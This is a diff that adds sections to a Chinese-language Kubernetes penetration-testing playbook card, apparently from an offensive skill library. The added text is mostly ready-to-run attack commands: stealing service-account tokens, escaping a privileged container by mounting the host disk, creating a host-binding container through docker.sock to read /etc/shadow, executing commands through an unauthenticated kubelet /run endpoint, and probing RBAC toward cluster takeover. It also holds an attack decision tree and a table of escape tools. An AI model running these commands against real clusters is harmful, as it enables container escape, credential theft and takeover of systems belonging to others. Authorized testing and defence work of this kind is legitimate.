@@ -122,6 +122,112 @@ kubectl --server=https://<TARGET>:6443 --insecure-skip-tls-verify --token="$(cat
   "securityContext":{"privileged":true},"volumeMounts":[{"name":"h","mountPath":"/host"}]}],
   "volumes":[{"name":"h","hostPath":{"path":"/"}}]}}'
 ```
+
+### 补充：Phase 1 环境识别（SA token / CA / namespace 一次取全）
+
+```bash
+# ① 确认在容器内
+cat /proc/1/cgroup 2>/dev/null | grep -qi 'docker\|kubepods\|containerd' && echo in-container
+ls /.dockerenv 2>/dev/null || ls /run/secrets/kubernetes.io 2>/dev/null
+hostname            # Pod 名通常含 deployment 名
+env | grep -i kube
+
+# ② K8s 环境信息（几乎每个 Pod 都有 SA token）
+SA_TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
+CA_CERT=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+NAMESPACE=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null)
+echo "$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT"
+
+# ③ 用 token 打本命名空间 pods（集群内地址，不需要 6443 外网可达）
+curl -sk -H "Authorization: Bearer $SA_TOKEN" \
+  "https://$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT/api/v1/namespaces/$NAMESPACE/pods"
+
+# ④ 外部端口面速查：6443 apiserver / 10250 kubelet / 10255 kubelet 只读 / 2379 etcd / 8080 apiserver insecure
+```
+
+### 补充：Phase 2 攻击决策树（先判位置，再选面，别按端口顺序试）
+
+```text
+当前位置？
+├─ 容器内部
+│   ├─ 特权容器（privileged=true / CapEff 含 SYS_ADMIN）→ 挂宿主盘 → 逃逸
+│   ├─ 挂了 hostPath / docker.sock / containerd.sock     → 逃逸
+│   ├─ 有 SA Token → SelfSubjectRulesReview / can-i → 按 RBAC 权限打
+│   ├─ 能 create pods / pods/exec / impersonate → 起特权 Pod 或进高权 Pod
+│   └─ 普通容器 → cgroup release_agent / 内核漏洞 / 静态 Pod
+├─ 可访问 kubelet(10250)  → 未授权即任意 Pod 命令执行（/pods + /run）
+├─ 可访问 apiserver(6443/8080)
+│   ├─ 匿名 200 → 直接创建特权 Pod
+│   └─ 有 token → can-i 列权限 → RBAC 面
+└─ 可访问 etcd(2379)     → 全量 Secrets / 快照
+```
+
+判据顺序固定：**先拿「我能做什么」（can-i）→ 再挑动作**，不要先起 Pod 后找权限。
+
+### 补充：Phase 3 容器逃逸速查（特权容器与 docker.sock）
+
+```bash
+# 特权判定：CapEff 全能力（不同内核位数不同，关键是含 SYS_ADMIN / bit21）
+cat /proc/1/status | grep -i cap
+grep -E 'CapEff|CapPrm' /proc/self/status
+
+# ① 挂宿主文件系统（设备名按 lsblk / fdisk -l 实测，别硬写 sda1）
+mkdir -p /tmp/hostroot
+lsblk 2>/dev/null || fdisk -l 2>/dev/null
+mount /dev/sda1 /tmp/hostroot && chroot /tmp/hostroot bash
+# 或宿主根已被 hostPath 挂进来
+ls /host/etc/shadow 2>/dev/null && head -1 /host/etc/shadow
+
+# ② Docker Socket（存在即可起特权容器挂宿主）
+ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null
+curl -s --unix-socket /var/run/docker.sock http://localhost/containers/json | head -c 300
+curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/containers/create?name=x \
+  -H 'Content-Type: application/json' \
+  -d '{"Image":"alpine","Cmd":["/bin/sh","-c","id; cat /etc/shadow"],"Binds":["/:/host"]}'
+```
+
+判据：`chroot` 进的 `/etc/shadow` 首行是宿主 `root:`；或 `containers/json` 能列出本 Pod 之外的容器。
+
+### 补充：Phase 4 Kubelet 未授权细节（`/pods` 与 `/run` 分开判）
+
+```bash
+# 清单（匿名可读时直接给全部容器，含 namespace/pod/container 名）
+curl -sk https://<TARGET>:10250/pods | jq -r '.items[] | "\(.metadata.namespace) \(.metadata.name) \(.spec.containers[0].name)"'
+# 只读老口
+curl -s http://<TARGET>:10255/pods | head -c 300
+# 命令执行（POST，`cmd` 参数；回显是纯文本）
+curl -sk -X POST https://<TARGET>:10250/run/<NS>/<POD>/<CONTAINER> -d 'cmd=id'
+```
+
+`/pods` 与 `/run` 的鉴权分支不同：`/pods` 回 403 不代表 `/run` 不可用，两条各单发一次再下结论。
+
+### 补充：Phase 5 集群接管（SelfSubjectAccessReview 与自评权限）
+
+```bash
+# 用 SA token 自评「能不能 create pods」（比 can-i 更适合只有 curl 的环境）
+curl -sk -H "Authorization: Bearer $SA_TOKEN" -H 'Content-Type: application/json' \
+  "https://<TARGET>:6443/apis/authorization.k8s.io/v1/selfsubjectaccessreviews" \
+  -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectAccessReview",
+       "spec":{"resourceAttributes":{"verb":"create","resource":"pods"}}}'
+# 换资源再问一遍：pods/exec、secrets、nodes/proxy、impersonate
+curl -sk -H "Authorization: Bearer $SA_TOKEN" -H 'Content-Type: application/json' \
+  "https://<TARGET>:6443/apis/authorization.k8s.io/v1/selfsubjectrulesreviews" \
+  -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"default"}}'
+```
+
+判据：`allowed:true` 且随后真能起特权 Pod 并 exec 到宿主，才算集群接管；只有 `allowed:true` 是 `hint`。
+
+### 补充：工具速查
+
+| 工具 | 用途 |
+|---|---|
+| `kubectl` | 集群管理、`auth can-i`、起 Pod / exec |
+| `kubeletctl` | kubelet 10250 的 `/pods`、`/run`、`/exec` 一把梭 |
+| `CDK` | 容器逃逸自动化（无依赖单文件，容器内直接跑） |
+| `PEIRATES` | K8s 渗透框架（枚举 + 逃逸 + 权限提升链） |
+| `etcdctl` | etcd 读取与 `snapshot save` |
+| `websocat` | `/exec` 的 websocket 通道 |
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
@@ -138,10 +244,14 @@ kubectl --server=https://<TARGET>:6443 --insecure-skip-tls-verify --token="$(cat
 4. **`CapEff` 不是 `1ffffffffff` 就判"非特权"**：`CAP_SYS_ADMIN`（bit 21）单独存在也能挂 cgroup 与宿主盘，看位不看整数值。
 5. **`nsenter -t 1` 报 `Operation not permitted` 就判"逃不了"**：那是 `hostPID=false`。转 hostPath / docker.sock / 静态 Pod 三条路，别用一条路否掉全部。
 6. **etcd 连上但 `get /` 空**：v3 必须 `--prefix`，且路径前缀是 `/registry/`；没加 prefix 只返回那个精确 key。
+7. **`curl --unix-socket docker.sock` 通不了就判"没有 sock"**：socket 文件在但当前进程不在 docker 组 / 无访问权限（`ls -la` 看属组与 mode）；`/run/containerd/containerd.sock` 常是第二条路。
+8. **特权容器里 `mount /dev/sda1` 失败就判"逃不了"**：容器内设备名常常不是 `sda1`，`lsblk`/`fdisk -l` 看真实设备；或者宿主根早已被 `hostPath` 挂在 `/host`。
+9. **SelfSubjectAccessReview 回 `allowed:false` 就判死**：它只回答「这个动词 + 这个资源」，换 `pods/exec`、`secrets`、`nodes/proxy`、`impersonate` 再问，常有一条为 true。
+10. **只探 `/pods` 不看 `/run`（或反过来）**：两者鉴权分支不同，一个 403 另一个可用；两条各单发一次再判。
 ## 六、清理与留痕
 - 清对象：删掉自己建的 Pod / Deployment / clusterrolebinding（`kubectl delete clusterrolebinding own`），删掉 `/tmp/cg`、`/tmp/pwned`、`/mnt/h` 挂载点。
 - 恢复挂载：`umount /mnt/h`、`umount /tmp/cg`，`rmdir` 空目录；确认 `/etc/kubernetes/manifests` 下没有自己写的 yaml。
 - 处置 token：本次用过的 SA token 视为已泄露，在报告里点名（`namespace:sa`），便于客户轮转。
 - 留痕四件套：入口（端口+接口）、跨层判据（`/host/etc/shadow` 首行或 `nsenter` 后的 `hostname`）、宿主侧可见结果、用到的 token 来源路径。落 `runs/k8s-<host>.md`。
-## 七、与相邻卡的分工
+## 七、与相邻卡分工
 本卡负责"从集群外或容器内跨到宿主"这一段，并对 apiserver/kubelet/etcd 三个面给出唯一判据。逃逸到宿主之后的翻文件、找凭据、提权交 `host-post-exploit`；从 Pod 里拿到云元数据或 AK/SK 之后的枚举提权交 `cloud-iam-privesc`；集群内网段铺面交 `internal-pivot-scan`，隧道交 `tunnel-c2`；镜像里的源码与密钥交 `source-leak-git-env`。
